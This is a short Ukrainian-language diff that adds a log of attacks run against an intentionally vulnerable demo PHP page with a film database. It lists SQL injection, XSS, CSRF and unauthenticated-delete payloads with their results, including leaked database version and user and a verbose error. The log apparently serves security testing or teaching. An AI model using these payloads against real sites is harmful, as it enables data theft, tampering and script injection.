@@ -1,0 +1,8 @@
+Вивід атак на навмисно вразливу копію (tests/vulnerable_demo/vulnerable.php), БД з 1007 фільмами:
+SQLi  genre=' OR '1'='1                    -> повернуто 1007 рядків (вся таблиця)
+SQLi  UNION SELECT version(),user()         -> <td>10.11.14-MariaDB-0ubuntu0.24.04.1</td><td>root@localhost</td>
+XSS   title=<script>alert(1)</script>       -> у HTML: <td><script>alert(1)</script></td> (виконається в браузері)
+XSS   director=<img src=x onerror=alert(1)> -> у HTML: <td><img src=x onerror=alert(1)></td>
+CSRF  POST action=rate&id=1&rating=1 без токена -> "ok", rating фільму id=1: 5.93 -> 1.00
+GET   ?delete=2                             -> "deleted", фільм id=2 видалено
+Error genre='                               -> Fatal error: Uncaught PDOException: SQLSTATE[42000] ... 1064 You have an error in your SQL syntax ... (шлях до файлу, стек)
